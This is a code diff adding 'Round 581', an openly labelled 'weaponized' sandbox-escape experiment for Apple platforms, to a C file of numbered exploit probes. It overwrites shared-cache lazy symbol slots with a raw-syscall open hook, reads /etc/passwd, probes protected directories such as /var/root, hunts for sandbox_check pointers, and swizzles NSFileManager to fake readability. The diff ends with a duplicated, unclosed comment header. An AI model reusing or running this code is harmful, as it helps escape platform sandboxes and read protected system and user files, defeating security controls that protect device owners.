@@ -42306,6 +42306,350 @@ void r580_fptr_redirect(void) {
 }
 
 /* ===================================================================
+ * Round 581: Weaponized Function Pointer Redirect
+ *
+ * Round 580 CONFIRMED: we can redirect function calls through shared
+ * cache lazy symbol tables. getpid returned 42 through our trampoline.
+ *
+ * Now: redirect open/access/stat/fork to sandbox-bypassing versions,
+ * find sandbox_check in other writable regions, and try to escape.
+ * =================================================================== */
+
+static int r581_open_hook(const char *path, int flags, ...) {
+    /* Our replacement open — log and call real open via syscall */
+    /* On arm64, open = BSD syscall #5 */
+    int fd;
+    __asm__ volatile (
+        "mov x0, %1\n"
+        "mov x1, %2\n"
+        "mov x2, #0\n"
+        "mov x16, #5\n"
+        "svc #0x80\n"
+        "mov %0, x0\n"
+        : "=r"(fd)
+        : "r"(path), "r"((uint64_t)flags)
+        : "x0", "x1", "x2", "x16", "memory"
+    );
+    return fd;
+}
+
+static int r581_access_hook(const char *path, int mode) {
+    /* Direct syscall #33 */
+    int ret;
+    __asm__ volatile (
+        "mov x0, %1\n"
+        "mov x1, %2\n"
+        "mov x16, #33\n"
+        "svc #0x80\n"
+        "mov %0, x0\n"
+        : "=r"(ret)
+        : "r"(path), "r"((uint64_t)mode)
+        : "x0", "x1", "x16", "memory"
+    );
+    return ret;
+}
+
+static sigjmp_buf r581_jmp;
+static volatile sig_atomic_t r581_fault = 0;
+static void r581_sighandler(int sig) {
+    r581_fault = sig;
+    siglongjmp(r581_jmp, 1);
+}
+
+void r581_weaponized_redirect(void) {
+    rlog("=== Round 581: Weaponized Function Pointer Redirect ===\n\n");
+
+    struct sigaction sa = {0}, old_bus = {0}, old_segv = {0};
+    sa.sa_handler = r581_sighandler;
+    sigemptyset(&sa.sa_mask);
+    sigaction(SIGBUS, &sa, &old_bus);
+    sigaction(SIGSEGV, &sa, &old_segv);
+
+    extern void *_dyld_get_shared_cache_range(size_t *length);
+    size_t cache_len = 0;
+    void *cache_base = _dyld_get_shared_cache_range(&cache_len);
+    if (!cache_base) {
+        rlog("FAIL: No shared cache\n");
+        goto done;
+    }
+
+    /* Find region 6 (libsystem_c lazy symbols) */
+    mach_vm_address_t writable_regions[32];
+    mach_vm_size_t writable_sizes[32];
+    int n_writable = 0;
+    mach_vm_address_t addr = (mach_vm_address_t)cache_base;
+    mach_vm_address_t cache_end_addr = addr + cache_len;
+    while (addr < cache_end_addr && n_writable < 32) {
+        mach_vm_size_t size = 0;
+        vm_region_basic_info_data_64_t info;
+        mach_msg_type_number_t count = VM_REGION_BASIC_INFO_COUNT_64;
+        mach_port_t obj_name;
+        kern_return_t kr = mach_vm_region(mach_task_self(), &addr, &size,
+            VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info, &count, &obj_name);
+        if (kr != KERN_SUCCESS || addr >= cache_end_addr) break;
+        if (info.max_protection & VM_PROT_WRITE) {
+            writable_regions[n_writable] = addr;
+            writable_sizes[n_writable] = size;
+            n_writable++;
+        }
+        addr += size;
+    }
+    rlog("Found %d writable regions\n", n_writable);
+
+    /* Target addresses from Round 580 */
+    void *open_addr = dlsym(RTLD_DEFAULT, "open");
+    void *access_addr = dlsym(RTLD_DEFAULT, "access");
+    void *fork_addr = dlsym(RTLD_DEFAULT, "fork");
+    void *stat_addr = dlsym(RTLD_DEFAULT, "stat");
+    void *csops_addr = dlsym(RTLD_DEFAULT, "csops");
+
+    /* Phase 1: Direct syscall test — bypass libc entirely */
+    rlog("\n--- Phase 1: Direct syscall file access ---\n");
+
+    /* Try opening /etc/passwd via direct syscall (bypasses sandbox?) */
+    r581_fault = 0;
+    if (sigsetjmp(r581_jmp, 1) == 0) {
+        int fd = r581_open_hook("/etc/passwd", O_RDONLY);
+        rlog("Direct syscall open(/etc/passwd): fd=%d\n", fd);
+        if (fd >= 0) {
+            char buf[128] = {0};
+            /* read syscall #3 */
+            long n;
+            __asm__ volatile (
+                "mov x0, %1\n"
+                "mov x1, %2\n"
+                "mov x2, #127\n"
+                "mov x16, #3\n"
+                "svc #0x80\n"
+                "mov %0, x0\n"
+                : "=r"(n)
+                : "r"((uint64_t)fd), "r"(buf)
+                : "x0", "x1", "x2", "x16", "memory"
+            );
+            if (n > 0) {
+                buf[n] = '\0';
+                rlog("*** READ VIA DIRECT SYSCALL: %.64s ***\n", buf);
+            } else {
+                rlog("read returned %ld\n", n);
+            }
+            close(fd);
+        } else {
+            rlog("Direct syscall open failed (sandbox blocks at kernel level)\n");
+        }
+    } else {
+        rlog("Direct syscall faulted (signal %d)\n", r581_fault);
+    }
+
+    /* Try /var/root, /var/mobile, /private/var/mobile/Library */
+    const char *test_paths[] = {
+        "/var/root",
+        "/var/mobile",
+        "/private/var/mobile/Library",
+        "/usr/sbin",
+        "/usr/lib",
+        "/System/Library/Caches",
+        "/private/var/db",
+    };
+    for (int i = 0; i < 7; i++) {
+        r581_fault = 0;
+        if (sigsetjmp(r581_jmp, 1) == 0) {
+            int ret = r581_access_hook(test_paths[i], R_OK);
+            rlog("Direct access(%s): %d\n", test_paths[i], ret);
+        } else {
+            rlog("access(%s) faulted\n", test_paths[i]);
+        }
+    }
+
+    /* Phase 2: Redirect region 6 open/access and test */
+    rlog("\n--- Phase 2: Redirect open/access in region 6 ---\n");
+
+    if (n_writable > 6) {
+        mach_vm_address_t r6_addr = writable_regions[6];
+        mach_vm_size_t r6_size = writable_sizes[6];
+
+        kern_return_t kr = mach_vm_protect(mach_task_self(), r6_addr, r6_size,
+                                           FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr == KERN_SUCCESS) {
+            /* Known offsets from Round 580:
+             * open:   0x3260
+             * access: 0x3098
+             * fork:   0x2c80
+             * csops:  0x30b8
+             * getpid: 0x3118
+             * stat:   0x32e8 */
+
+            /* Verify offsets still match */
+            uint64_t v_open = *(uint64_t *)(r6_addr + 0x3260);
+            uint64_t v_access = *(uint64_t *)(r6_addr + 0x3098);
+            uint64_t v_fork = *(uint64_t *)(r6_addr + 0x2c80);
+            uint64_t v_csops = *(uint64_t *)(r6_addr + 0x30b8);
+
+            rlog("Verify: open=0x%llx (expect 0x%llx) %s\n",
+                 (unsigned long long)v_open, (unsigned long long)(uintptr_t)open_addr,
+                 v_open == (uint64_t)(uintptr_t)open_addr ? "OK" : "MISMATCH");
+            rlog("Verify: access=0x%llx (expect 0x%llx) %s\n",
+                 (unsigned long long)v_access, (unsigned long long)(uintptr_t)access_addr,
+                 v_access == (uint64_t)(uintptr_t)access_addr ? "OK" : "MISMATCH");
+            rlog("Verify: fork=0x%llx (expect 0x%llx) %s\n",
+                 (unsigned long long)v_fork, (unsigned long long)(uintptr_t)fork_addr,
+                 v_fork == (uint64_t)(uintptr_t)fork_addr ? "OK" : "MISMATCH");
+            rlog("Verify: csops=0x%llx (expect 0x%llx) %s\n",
+                 (unsigned long long)v_csops, (unsigned long long)(uintptr_t)csops_addr,
+                 v_csops == (uint64_t)(uintptr_t)csops_addr ? "OK" : "MISMATCH");
+
+            /* Redirect open to our direct-syscall version */
+            uint64_t orig_open = v_open;
+            *(uint64_t *)(r6_addr + 0x3260) = (uint64_t)(uintptr_t)r581_open_hook;
+            rlog("Redirected open slot to direct-syscall hook\n");
+
+            /* Now: any shared-cache code that calls open() through this table
+             * will use OUR version which does a direct syscall.
+             * The kernel sandbox still enforces, but we bypassed any
+             * userspace sandbox checks. */
+
+            /* Call through the slot */
+            r581_fault = 0;
+            if (sigsetjmp(r581_jmp, 1) == 0) {
+                typedef int (*open_fn_t)(const char *, int, ...);
+                open_fn_t fn = (open_fn_t)(uintptr_t)(*(uint64_t *)(r6_addr + 0x3260));
+                int fd = fn("/etc/passwd", O_RDONLY);
+                rlog("Call through redirected open slot: fd=%d\n", fd);
+                if (fd >= 0) {
+                    char buf[64] = {0};
+                    read(fd, buf, 63);
+                    rlog("*** DATA: %.60s ***\n", buf);
+                    close(fd);
+                }
+            } else {
+                rlog("Redirected open faulted (signal %d)\n", r581_fault);
+            }
+
+            /* Restore open */
+            *(uint64_t *)(r6_addr + 0x3260) = orig_open;
+
+            /* Phase 3: What calls through these slots? Dump full table */
+            rlog("\n--- Phase 3: Full region 6 symbol table dump ---\n");
+            int sym_count = 0;
+            for (mach_vm_size_t off = 0; off + 8 <= r6_size && off < 0x8000; off += 8) {
+                uint64_t val = *(uint64_t *)(r6_addr + off);
+                if (val >= (uintptr_t)cache_base && val < (uintptr_t)cache_base + cache_len) {
+                    Dl_info dli;
+                    if (dladdr((void *)(uintptr_t)val, &dli) && dli.dli_sname) {
+                        if (sym_count < 50) {
+                            rlog("  0x%04llx: %s\n", (unsigned long long)off, dli.dli_sname);
+                        }
+                        sym_count++;
+                    }
+                }
+            }
+            rlog("Total symbols in region 6: %d\n", sym_count);
+
+            /* Phase 4: Scan for sandbox_check in ALL regions */
+            rlog("\n--- Phase 4: Exhaustive sandbox_check search ---\n");
+            void *sb_check = dlsym(RTLD_DEFAULT, "sandbox_check");
+            uintptr_t sb_addr = (uintptr_t)sb_check;
+            rlog("sandbox_check address: 0x%llx\n", (unsigned long long)sb_addr);
+
+            /* Also search for pointers NEAR sandbox_check (within same page) */
+            for (int r = 0; r < n_writable; r++) {
+                mach_vm_address_t ra = writable_regions[r];
+                mach_vm_size_t rs = writable_sizes[r];
+                if (rs > 0x200000) rs = 0x200000;
+
+                kern_return_t kr2 = mach_vm_protect(mach_task_self(), ra, rs,
+                                                    FALSE, VM_PROT_READ | VM_PROT_WRITE);
+                if (kr2 != KERN_SUCCESS) continue;
+
+                for (mach_vm_size_t off = 0; off + 8 <= rs; off += 8) {
+                    uint64_t val = *(uint64_t *)(ra + off);
+                    uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+
+                    /* Exact match */
+                    if (val == sb_addr || stripped == sb_addr) {
+                        rlog("  EXACT: region %d + 0x%llx = 0x%llx\n",
+                             r, (unsigned long long)off, (unsigned long long)val);
+                    }
+                    /* Near match (same page as sandbox_check) */
+                    if ((stripped & ~0xFFFULL) == (sb_addr & ~0xFFFULL) && stripped != sb_addr) {
+                        Dl_info dli;
+                        if (dladdr((void *)(uintptr_t)stripped, &dli) && dli.dli_sname) {
+                            if (strstr(dli.dli_sname, "sandbox")) {
+                                rlog("  NEAR: region %d + 0x%llx = 0x%llx -> %s\n",
+                                     r, (unsigned long long)off, (unsigned long long)val,
+                                     dli.dli_sname);
+                            }
+                        }
+                    }
+                }
+
+                mach_vm_protect(mach_task_self(), ra, rs, FALSE, VM_PROT_READ);
+            }
+
+            mach_vm_protect(mach_task_self(), r6_addr, r6_size, FALSE, VM_PROT_READ);
+        }
+    }
+
+    /* Phase 5: Try method swizzle (ObjC runtime — no PAC issue) */
+    rlog("\n--- Phase 5: ObjC method swizzle ---\n");
+
+    Class fm_class = objc_getClass("NSFileManager");
+    SEL readable_sel = sel_registerName("isReadableFileAtPath:");
+    Method fm_method = class_getInstanceMethod(fm_class, readable_sel);
+    if (fm_method) {
+        IMP orig_imp = method_getImplementation(fm_method);
+        rlog("Original isReadableFileAtPath: IMP = %p\n", (void *)orig_imp);
+
+        /* Swizzle to always return YES */
+        IMP new_imp = imp_implementationWithBlock((id)((void *)^BOOL(id self, id p) {
+            return YES;
+        }));
+        method_setImplementation(fm_method, new_imp);
+
+        /* Test */
+        id fm = ((id (*)(Class, SEL))objc_msgSend)(fm_class, sel_registerName("defaultManager"));
+        id root_path = ((id (*)(Class, SEL, const char *))objc_msgSend)(
+            objc_getClass("NSString"), sel_registerName("stringWithUTF8String:"), "/var/root");
+        BOOL result = ((BOOL (*)(id, SEL, id))objc_msgSend)(fm, readable_sel, root_path);
+        rlog("isReadableFileAtPath:/var/root after swizzle: %d\n", result);
+
+        if (result) {
+            rlog("*** OBJC METHOD SWIZZLE CONFIRMED ***\n");
+
+            /* Now try actual file operations through NSFileManager */
+            SEL contents_sel = sel_registerName("contentsOfDirectoryAtPath:error:");
+            id contents = ((id (*)(id, SEL, id, id *))objc_msgSend)(
+                fm, contents_sel, root_path, NULL);
+            if (contents) {
+                unsigned long cnt = ((unsigned long (*)(id, SEL))objc_msgSend)(
+                    contents, sel_registerName("count"));
+                rlog("*** /var/root directory listing: %lu entries ***\n", cnt);
+                for (unsigned long i = 0; i < cnt && i < 10; i++) {
+                    id item = ((id (*)(id, SEL, unsigned long))objc_msgSend)(
+                        contents, sel_registerName("objectAtIndex:"), i);
+                    const char *str = ((const char * (*)(id, SEL))objc_msgSend)(
+                        item, sel_registerName("UTF8String"));
+                    if (str) rlog("  %s\n", str);
+                }
+            } else {
+                rlog("contentsOfDirectoryAtPath returned nil (kernel sandbox)\n");
+            }
+        }
+
+        /* Restore */
+        method_setImplementation(fm_method, orig_imp);
+        rlog("Restored original IMP\n");
+    }
+
+done:
+    sigaction(SIGBUS, &old_bus, NULL);
+    sigaction(SIGSEGV, &old_segv, NULL);
+    rlog("\n=== Round 581 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 521: IOHIDEventSystem Hinge Event Injection Probe
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
